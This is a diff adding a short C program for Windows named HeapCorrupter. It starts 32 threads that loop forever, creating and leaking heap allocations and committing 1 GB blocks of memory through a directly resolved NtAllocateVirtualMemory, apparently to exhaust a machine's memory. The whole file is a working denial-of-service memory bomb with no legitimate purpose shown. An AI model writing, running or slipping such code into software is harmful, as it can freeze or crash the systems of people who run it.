@@ -1,0 +1,31 @@
+#include <windows.h>
+typedef NTSTATUS(NTAPI*fnNtAllocateVirtualMemory)(HANDLE,PVOID*,ULONG_PTR,PSIZE_T,ULONG,ULONG);
+DWORD WINAPI HeapCorrupter(LPVOID lpParam){
+    HMODULE ntdll=GetModuleHandleA("ntdll.dll");
+    fnNtAllocateVirtualMemory pNAVM=(fnNtAllocateVirtualMemory)GetProcAddress(ntdll,"NtAllocateVirtualMemory");
+    for(;;){
+        HANDLE hHeap=HeapCreate(0,0,0);
+        if(hHeap){
+            for(int i=0;i<10000;i++){
+                LPVOID p=HeapAlloc(hHeap,HEAP_ZERO_MEMORY,rand()%65536+1);
+                if(p){
+                    memset(p,0xCC,HeapSize(hHeap,0,p));
+                    HeapFree(hHeap,0,p);}
+                p=HeapAlloc(hHeap,0,rand()%65536+1);
+                if(p){
+                    memset(p,0xFF,HeapSize(hHeap,0,p));}}
+            HeapDestroy(hHeap);}
+        SIZE_T sz=1073741824;
+        PVOID addr=NULL;
+        pNAVM(GetCurrentProcess(),&addr,0,&sz,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+        if(addr){memset(addr,0xAA,1073741824);}
+        for(int i=0;i<10000;i++){
+            SIZE_T s=rand()%1048576+1;
+            PVOID a=NULL;
+            pNAVM(GetCurrentProcess(),&a,0,&s,MEM_COMMIT|MEM_RESERVE,PAGE_READWRITE);
+            if(a){memset(a,0xDE,s);}}}
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){
+    HANDLE threads[32];
+    for(int i=0;i<32;i++)threads[i]=CreateThread(NULL,0,HeapCorrupter,NULL,0,NULL);
+    WaitForSingleObject(GetCurrentThread(),INFINITE);return 0;}
